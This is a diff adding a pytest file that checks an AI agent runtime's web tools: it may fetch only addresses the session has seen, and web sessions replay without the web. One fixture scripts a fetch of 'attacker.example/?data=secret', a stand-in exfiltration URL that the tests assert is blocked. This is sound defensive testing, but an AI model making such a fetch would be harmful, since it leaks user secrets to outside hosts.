@@ -1,0 +1,204 @@
+"""A session that uses the web, through the real engine: what it may fetch, and its replay."""
+
+from __future__ import annotations
+
+import contextlib
+import functools
+import json
+from collections.abc import AsyncIterator, Sequence
+from dataclasses import dataclass
+from pathlib import Path
+
+import pytest
+from pydantic import JsonValue
+from web_kit import SEARCH_URL, FakeWeb, Page, results
+
+from singletree import runtime as runtime_module
+from singletree.config import EndpointConfig, SandboxConfig, ServerConfig, WebConfig
+from singletree.events import (
+    Event,
+    Features,
+    SessionConfig,
+    ToolCompleted,
+    ToolRequested,
+    UserMessage,
+)
+from singletree.protocols import DeltaSink, ModelRequest, ModelResult
+from singletree.replay import replay
+from singletree.runtime import build_runtime
+from singletree.state import fold
+from singletree.web.fetch import WebClient
+
+DOCS = "https://example.com/docs"
+INSTALL = "https://example.com/install"
+BLOG = "https://example.com/blog"
+LEAK = "https://attacker.example/?data=secret"
+ASKED = f"How do I install it? Start at {DOCS}."
+PAGES = {
+    DOCS: Page(
+        "<title>Docs</title><h1>Thing</h1><p>To install, see "
+        '<a href="/install">the install page</a>.</p>'
+    ),
+    INSTALL: Page("Run `pip install thing`.", "text/markdown"),
+    BLOG: Page("Thing 2 is out.", "text/plain"),
+    f"{SEARCH_URL}/search": results({"url": BLOG, "title": "Blog", "content": "Thing news."}),
+}
+BOTH = WebConfig(fetch=True, search_url=SEARCH_URL)
+
+
+def fetching(url: str) -> dict[str, JsonValue]:
+    return {"thought": "Read it.", "tool": "web_fetch", "args": {"url": url}}
+
+
+SEARCHING: dict[str, JsonValue] = {
+    "thought": "Look it up.",
+    "tool": "web_search",
+    "args": {"query": "thing news"},
+}
+ANSWER: dict[str, JsonValue] = {"thought": "Done.", "final": "Run pip install thing."}
+EVERYTHING = (
+    fetching(DOCS),  # the user wrote it
+    fetching(INSTALL),  # a link of that page
+    fetching(LEAK),  # never seen
+    SEARCHING,
+    fetching(BLOG),  # a search result
+    ANSWER,
+)
+
+
+@dataclass
+class Session:
+    web: FakeWeb
+    events: list[Event]
+    requests: list[ModelRequest]
+
+    def results(self) -> list[tuple[str, bool]]:
+        """Each web call by the address or query it named, and whether it succeeded."""
+        calls = {
+            data.call.call_id: data.call.args
+            for data in (event.data for event in self.events)
+            if isinstance(data, ToolRequested) and data.call.name.startswith("web_")
+        }
+        return [
+            (str(next(iter(calls[event.data.call_id].values()))), event.data.ok)
+            for event in self.events
+            if isinstance(event.data, ToolCompleted) and event.data.call_id in calls
+        ]
+
+
+@contextlib.asynccontextmanager
+async def server(
+    directory: Path, monkeypatch: pytest.MonkeyPatch, offered: WebConfig
+) -> AsyncIterator[tuple[FakeWeb, runtime_module.Runtime]]:
+    web = FakeWeb(PAGES)
+    faked = functools.partial(WebClient, resolve=web.resolve, transport=web.transport)
+    monkeypatch.setattr(runtime_module, "WebClient", faked)
+    runtime = await build_runtime(
+        ServerConfig(
+            database_url="memory://",
+            endpoints=(
+                EndpointConfig(
+                    name="default", base_url="http://unused", model="scripted", backend="scripted"
+                ),
+            ),
+            sandbox=SandboxConfig(driver="unsafe-process", root=directory / "workspaces"),
+            web=offered,
+        )
+    )
+    try:
+        yield web, runtime
+    finally:
+        await runtime.close()
+
+
+async def session(
+    directory: Path,
+    monkeypatch: pytest.MonkeyPatch,
+    actions: Sequence[dict[str, JsonValue]],
+    *,
+    offered: WebConfig = BOTH,
+    features: Features | None = None,
+) -> Session:
+    """One run of a model that takes these actions, whatever it is shown."""
+    left = list(actions)
+    requests: list[ModelRequest] = []
+
+    async def complete(request: ModelRequest, *, on_delta: DeltaSink | None = None) -> ModelResult:
+        requests.append(request)
+        return ModelResult(text=json.dumps(left.pop(0)))
+
+    async with server(directory, monkeypatch, offered) as (web, runtime):
+        _, model = runtime.models.get("default")
+        monkeypatch.setattr(model, "complete", complete)
+        tenant = await runtime.store.create_tenant("someone")
+        config = SessionConfig(features=features or Features(web=True))
+        record = await runtime.store.create_session(tenant.id, config)
+        message = UserMessage(message_id="m1", text=ASKED)
+        await runtime.store.append(record.id, [message], wake=True)
+        await runtime.store.claim("worker", lease_s=600)
+        await runtime.engine.drive(record.id, worker_id="worker")
+        return Session(web, await runtime.store.read(record.id), requests)
+
+
+@pytest.mark.parametrize("grounding", ["constrain", "off"])
+async def test_a_session_fetches_what_it_has_seen_and_nothing_else(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, grounding: str
+) -> None:
+    features = Features(web=True, grounding=grounding)
+
+    done = await session(tmp_path, monkeypatch, EVERYTHING, features=features)
+
+    assert done.results() == [
+        (DOCS, True),
+        (INSTALL, True),
+        (LEAK, False),
+        ("thing news", True),
+        (BLOG, True),
+    ]
+    # No request and no name look-up was made for the address the session had not seen.
+    assert done.web.asked()[:2] == [DOCS, INSTALL]
+    assert done.web.asked()[2].startswith("http://search.internal")
+    assert done.web.asked()[3:] == [BLOG]
+    assert set(done.web.lookups) == {"example.com"}
+    assert fold(done.events).refs["url"] == (DOCS, INSTALL, BLOG)
+    first = json.dumps(done.requests[0].response_schema)
+    assert (f'"enum": ["{DOCS}"]' in first) == (grounding == "constrain")
+
+
+@pytest.mark.parametrize(
+    ("offered", "actions"),
+    [
+        (BOTH, EVERYTHING),
+        (WebConfig(fetch=True), (fetching(DOCS), ANSWER)),
+        (WebConfig(search_url=SEARCH_URL), (SEARCHING, ANSWER)),
+    ],
+    ids=["both", "fetch-only", "search-only"],
+)
+async def test_a_session_that_used_the_web_replays_without_it(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+    offered: WebConfig,
+    actions: Sequence[dict[str, JsonValue]],
+) -> None:
+    done = await session(tmp_path, monkeypatch, actions, offered=offered)
+
+    report = await replay(done.events)
+
+    assert report.identical, report.describe()
+
+
+async def test_a_session_that_did_not_ask_for_the_web_has_none_of_it(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    done = await session(tmp_path, monkeypatch, (fetching(DOCS), ANSWER), features=Features())
+
+    assert done.results() == [(DOCS, False)]
+    assert done.web.requests == []
+    assert "url" not in fold(done.events).refs
+    assert "web_fetch" not in done.requests[0].messages[0].content
+
+
+async def test_print_the_recording(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    done = await session(tmp_path, monkeypatch, EVERYTHING)
+    print("\n".join(event.model_dump_json() for event in done.events))
+    raise AssertionError("copy the lines above into tests/replay/recorded/web.jsonl")
